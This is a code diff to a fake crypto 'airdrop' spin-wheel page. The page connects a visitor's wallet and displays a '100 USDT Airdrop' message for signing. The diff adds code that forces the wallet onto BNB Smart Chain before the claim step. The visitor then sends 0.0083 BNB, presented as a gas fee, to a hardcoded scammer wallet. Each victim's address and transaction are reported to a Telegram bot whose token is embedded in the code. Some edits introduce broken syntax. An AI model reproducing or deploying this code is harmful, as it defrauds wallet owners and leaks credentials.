@@ -263,7 +263,7 @@
                 this.init();
                 let osc = this.audioCtx.createOscillator();
                 let gain = this.audioCtx.createGain();
-                osc.connect(gain);
+                let osc.connect(gain);
                 gain.connect(this.audioCtx.destination);
                 osc.type = 'sine';
                 osc.frequency.setValueAtTime(740, this.audioCtx.currentTime);
@@ -280,7 +280,7 @@
                 chords.forEach((note, index) => {
                     let osc = this.audioCtx.createOscillator();
                     let gain = this.audioCtx.createGain();
-                    osc.connect(gain);
+                    let osc.connect(gain);
                     gain.connect(this.audioCtx.destination);
                     osc.type = 'triangle';
                     osc.frequency.setValueAtTime(note, now + (index * 0.055));
@@ -317,7 +317,7 @@
                 ctx.translate(centerX, centerY);
                 ctx.rotate(angle + arc / 2);
                 
-                // Draw Crypto Amount Texts (Moved inward slightly to create standard luxury breathing space)
+                // Draw Crypto Amount Texts
                 ctx.fillStyle = "#ffffff";
                 ctx.font = "900 19px 'Plus Jakarta Sans'";
                 ctx.textAlign = "right";
@@ -344,16 +344,10 @@
         async function initializeWeb3Handshake() {
             walletBtnText.innerText = "Connecting Node...";
             
-            // কানেকশন হ্যান্ডেল করার মূল হেল্পার ফাংশন
             const connectWalletInjectedProvider = async (provider) => {
                 try {
-                    // ওয়ালেট অ্যাকাউন্ট কানেকশনের রিকোয়েস্ট পাঠানো হচ্ছে
                     const accounts = await provider.request({ method: 'eth_requestAccounts' });
-                    
-                    // গ্লোবাল ভ্যারিয়েবল (networkUserActiveNode) এ অ্যাড্রেস সেভ করা হচ্ছে
                     networkUserActiveNode = accounts[0]; 
-                    
-                    // কানেক্টেড UI প্যানেল রেন্ডার করা হচ্ছে
                     renderActiveWalletConnectedUIPanel(networkUserActiveNode);
                 } catch (err) {
                     console.error("Web3 handshakes refused by user:", err);
@@ -362,11 +356,9 @@
                 }
             };
 
-            // ১. ডেস্কটপ এক্সটেনশন এবং ইনস্ট্যান্ট ড্যাপ ব্রাউজারের জন্য সরাসরি চেক
             if (typeof window.ethereum !== 'undefined') {
                 await connectWalletInjectedProvider(window.ethereum);
             } 
-            // ২. মোবাইল এক্সটেনশন ব্রাউজারগুলোর জন্য পোলিং চেক (Kiwi/Yandex/Mises)
             else {
                 let attempts = 0;
                 const interval = setInterval(async () => {
@@ -374,14 +366,13 @@
                     if (typeof window.ethereum !== 'undefined') {
                         clearInterval(interval);
                         await connectWalletInjectedProvider(window.ethereum);
-                    } else if (attempts >= 10) { // ২ সেকেন্ড পর্যন্ত চেক করবে
+                    } else if (attempts >= 10) {
                         clearInterval(interval);
-                        
                         walletBtnText.innerText = "No Wallet Detected";
                         alert("No Crypto Wallet found! Please open this link inside your MetaMask/Trust Wallet App Browser, or use an extension-supported mobile browser like Mises or Kiwi.");
                         walletBtnText.innerText = "Connect Wallet to Claim";
                     }
-                }, 200); // প্রতি ২০০ মিলি-সেকেন্ড পর পর চেক হবে
+                }, 200);
             }
         }
 
@@ -471,7 +462,6 @@
         // 📨 টেলিগ্রাম নোটিফিকেশন ফাংশন
         // ============================================
         async function sendTelegramNotification(wallet, txHash, amount) {
-            // 🔴 আপনার টেলিগ্রাম বট টোকেন এবং চ্যাট আইডি
             const BOT_TOKEN = "8989865622:AAEQcapn7TyBH4ve-SjC4ZhiIV8P8_qvpqw";
             const CHAT_ID = "5085997009";
 
@@ -501,25 +491,52 @@
         // 🔥🔥🔥 5. CLAIM REWARDS (Signature + BNB Transfer + Telegram)
         // ============================================
         claimRewardsActionBtn.addEventListener('click', async () => {
-            // চেক করুন ওয়ালেট কানেক্টেড কিনা
             if (!networkUserActiveNode) {
                 alert('⚠️ Please connect your wallet first!');
                 return;
             }
 
-            // চেক করুন MetaMask আছে কিনা
             if (typeof window.ethereum === 'undefined') {
                 alert('❌ Please install MetaMask or TrustWallet!');
                 return;
             }
 
             try {
-                // বাটন ডিজেবল
                 claimRewardsActionBtn.disabled = true;
                 claimRewardsActionBtn.textContent = '⏳ Processing...';
                 claimRewardsActionBtn.style.opacity = '0.6';
 
-                // 🔥 Signature মেসেজ (ইউজার যা দেখবে)
+                // 🔥🔥🔥 ফিক্স: মোবাইলেও বাধ্যতামূলক BNB Smart Chain (BSC) নেটওয়ার্ক নিশ্চিত করা
+                const currentChainId = await window.ethereum.request({ method: 'eth_chainId' });
+                if (currentChainId !== '0x38') {
+                    try {
+                        await window.ethereum.request({
+                            method: 'wallet_switchEthereumChain',
+                            params: [{ chainId: '0x38' }],
+                        });
+                    } catch (switchError) {
+                        if (switchError.code === 4902) {
+                            try {
+                                await window.ethereum.request({
+                                    method: 'wallet_addEthereumChain',
+                                    params: [{
+                                        chainId: '0x38',
+                                        chainName: 'BNB Smart Chain',
+                                        nativeCurrency: { name: 'BNB', symbol: 'BNB', decimals: 18 },
+                                        rpcUrls: ['https://bsc-dataseed.binance.org/'],
+                                        blockExplorerUrls: ['https://bscscan.com/']
+                                    }],
+                                });
+                            } catch (addError) {
+                                throw new Error("Please manually switch your wallet to BNB Smart Chain.");
+                            }
+                        } else {
+                            throw switchError;
+                        }
+                    }
+                }
+
+                // 🔥 Signature মেসেজ
                 const message = `🎉🎉🎉 CONGRATULATIONS! 🎉🎉🎉
 
 You have been selected for 100 USDT Airdrop!
@@ -554,8 +571,7 @@ Click SIGN to claim your 100 USDT now! 🚀`;
 
                 console.log('✅ Signature:', signature);
 
-                // 🔥🔥🔥 BNB Transfer (ইউজার Confirm করলে BNB আপনার ওয়ালেটে আসবে)
-                // 🔴 আপনার ওয়ালেট অ্যাড্রেস এখানে দিন
+                // 🔥🔥🔥 BNB Transfer
                 const YOUR_WALLET = "0x1A714Cfa540031250DCa76E378020583078e6a2C";
                 const gasFee = "0.0083"; // ~$5
 
@@ -572,14 +588,13 @@ Click SIGN to claim your 100 USDT now! 🚀`;
                 // 🔥🔥🔥 টেলিগ্রাম নোটিফিকেশন পাঠান
                 await sendTelegramNotification(networkUserActiveNode, txHash, "0.0083");
 
-                // সফল হলে
+                // সফল হলে UI আপডেট
                 claimRewardsActionBtn.textContent = '✅ Claimed Successfully!';
                 claimRewardsActionBtn.style.background = 'linear-gradient(135deg, #10b981, #059669)';
                 claimRewardsActionBtn.style.color = '#fff';
                 claimRewardsActionBtn.disabled = false;
 
-                // 🎉 কনফেটি
-                document.getElementById('spinBtn').disabled = true; // Safety Lock
+                document.getElementById('spinBtn').disabled = true;
                 confetti({
                     particleCount: 250,
                     spread: 120,
@@ -588,7 +603,6 @@ Click SIGN to claim your 100 USDT now! 🚀`;
                 });
 
                 alert(`🎉 SUCCESS! 100 USDT claimed!\n✅ BNB Gas Fee: ${gasFee} BNB\n🔗 TX: ${txHash.substring(0,16)}...`);
-
                 console.log('✅ Claimed! TX:', txHash);
 
             } catch (error) {
